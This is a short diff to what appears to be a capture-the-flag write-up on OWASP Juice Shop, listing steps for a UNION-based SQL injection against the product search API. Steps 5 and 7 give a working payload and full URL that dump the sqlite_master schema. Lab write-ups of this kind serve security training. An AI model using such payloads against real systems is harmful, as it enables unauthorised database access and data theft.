@@ -7,13 +7,13 @@
 4. Test UNION SELECT with increasing column counts until no error occurs
 5. Craft UNION injection payload: `')) UNION SELECT '1', '2', '3', '4', '5', '6', '7', '8', '9' FROM sqlite_master--`
 6. Inject directly into API endpoint `/rest/products/search?q=`
-7. Full URL: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=')) UNION SELECT '1', '2', '3', '4', '5', '6', '7', '8', '9' FROM sqlite_master--`
+7. Full URL: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=x')) UNION SELECT '1', '2', '3', '4', '5', '6', '7', '8', '9' FROM sqlite_master--`
 8. Successfully retrieve database schema from `sqlite_master` system table
 9. Analyze returned schema information
 
 ### Techniques used
 - **SQL Injection**
-- **UNION-based SQL injection**
+- **UNION based SQL injection**
 - **Schema enumeration**
 - **Column count detection**
 
